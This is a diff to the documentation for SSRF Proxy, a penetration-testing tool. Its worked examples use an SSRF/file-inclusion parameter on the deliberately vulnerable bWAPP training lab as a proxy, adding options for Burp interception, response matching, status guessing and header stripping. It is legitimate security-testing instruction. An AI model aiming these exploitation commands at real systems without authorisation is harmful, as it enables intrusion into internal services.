@@ -24,7 +24,7 @@ ssrf-proxy -u "http://bwapp.local/bWAPP/rlfi.php?ip=&language=xxURLxx"
   --rules urlencode
 ```
 
-This configuration is sufficient to use the SSRF as a proxy, however making use of SSRF Proxy's request and response modification options generally yields more reliable results.
+This configuration is sufficient to use the SSRF as a proxy, however effective usage of the request and response modification options will yield more accurate results.
 
 
 #### Debugging
@@ -34,12 +34,23 @@ The verbose `-v` and debug `-d` options may be useful while configuring SSRF Pro
 ```sh
 ssrf-proxy -u "http://bwapp.local/bWAPP/rlfi.php?ip=&language=xxURLxx"
   --cookie "PHPSESSID=<valid cookie>; security_level=0"
-  --rules urlencode -v -d
+  --rules urlencode
+  -v -d
+```
+
+Using an intercepting HTTP proxy such as Burp with `--proxy=PROXY` :
+
+```sh
+ssrf-proxy -u "http://bwapp.local/bWAPP/rlfi.php?ip=&language=xxURLxx"
+  --cookie "PHPSESSID=<valid cookie>; security_level=0"
+  --rules urlencode
+  -v -d
+  --proxy "http://127.0.0.1:8080"
 ```
 
 #### Response Modification
 
-Most importantly, the relevant response can be extracted by specifying a regex to match with the `--match` option:
+The relevant response can be extracted by specifying a regex to match with the `--match` option:
 
 ```sh
 ssrf-proxy -u "http://bwapp.local/bWAPP/rlfi.php?ip=&language=xxURLxx"
@@ -48,11 +59,27 @@ ssrf-proxy -u "http://bwapp.local/bWAPP/rlfi.php?ip=&language=xxURLxx"
   --match "</form>\s*<br />\s*(.+)\s*</div>\s*<div id=\"side\">"
 ```
 
-The `--strip=HEADERS` option removes the specified HTTP headers from the response. This can be useful to remove headers which hinder web browsing through the proxy (such as `content-disposition`), prevent `set-cookie` from setting new cookies, or remove inappropriate `transfer-encoding` headers).
+bee-box has PHP errors enabled by default. The `--guess-status` option takes advantage of PHP errors to infer the appropriate HTTP response status code and message.
 
-The `--guess-status` option attempts to guess the HTTP response status code and message.
+```sh
+ssrf-proxy -u "http://bwapp.local/bWAPP/rlfi.php?ip=&language=xxURLxx"
+  --cookie "PHPSESSID=<valid cookie>; security_level=0"
+  --rules urlencode
+  --match "</form>\s*<br />\s*(.+)\s*</div>\s*<div id=\"side\">"
+  --guess-status
+```
 
-The `--guess-mime` option attempts to guess the response content type and set the appropriate Content-Type header. The content type is determined by the file extension of the request URI.
+The `--guess-mime` option attempts to guess the response content type and set the appropriate `Content-Type` header. The content type is determined by the file extension of the request URI.
+
+```sh
+ssrf-proxy -u "http://bwapp.local/bWAPP/rlfi.php?ip=&language=xxURLxx"
+  --cookie "PHPSESSID=<valid cookie>; security_level=0"
+  --rules urlencode
+  --match "</form>\s*<br />\s*(.+)\s*</div>\s*<div id=\"side\">"
+  --guess-mime
+```
+
+The `--strip=HEADERS` option removes the specified HTTP headers from the response. This can be useful to remove inappropriate or undesirable headers such as `content-disposition`, `set-cookie` and `transfer-encoding`.
 
 #### Request Modification
 
